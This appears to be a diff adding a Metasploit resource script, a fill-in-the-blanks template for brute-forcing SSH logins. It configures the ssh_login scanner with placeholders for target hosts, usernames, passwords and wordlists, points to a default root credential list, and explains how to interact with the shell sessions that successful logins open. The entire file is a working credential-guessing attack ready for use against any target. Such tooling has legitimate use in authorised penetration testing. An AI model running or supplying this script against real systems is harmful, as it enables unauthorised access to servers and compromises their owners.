@@ -1,0 +1,36 @@
+# Metasploit Resource Script - SSH Brute Force Template
+# Usage: msfconsole -r ssh_bruteforce_template.rc
+#
+# FILL IN THE FOLLOWING PLACEHOLDERS:
+# {{RHOSTS}} - Target IP address or range
+# {{RPORT}} - SSH port (default: 22)
+# {{USERNAME}} - Target username or path to username file
+# {{PASSWORD}} - Target password or path to password file
+# {{USER_FILE}} - Path to username wordlist (optional)
+# {{PASS_FILE}} - Path to password wordlist (optional)
+# {{THREADS}} - Number of threads (e.g., 10)
+
+use auxiliary/scanner/ssh/ssh_login
+set RHOSTS {{RHOSTS}}
+set RPORT {{RPORT}}
+set THREADS {{THREADS}}
+set VERBOSE true
+set STOP_ON_SUCCESS true
+
+# Option 1: Single username and password
+set USERNAME {{USERNAME}}
+set PASSWORD {{PASSWORD}}
+
+# Option 2: Use wordlists (comment out Option 1 if using this)
+# set USER_FILE {{USER_FILE}}
+# set PASS_FILE {{PASS_FILE}}
+
+# Option 3: Use common credentials
+# set USERPASS_FILE /usr/share/wordlists/metasploit/root_userpass.txt
+
+# Run the brute force
+run
+
+# Note: Successful logins will create sessions
+# Use 'sessions -l' to list sessions
+# Use 'sessions -i <id>' to interact with a session
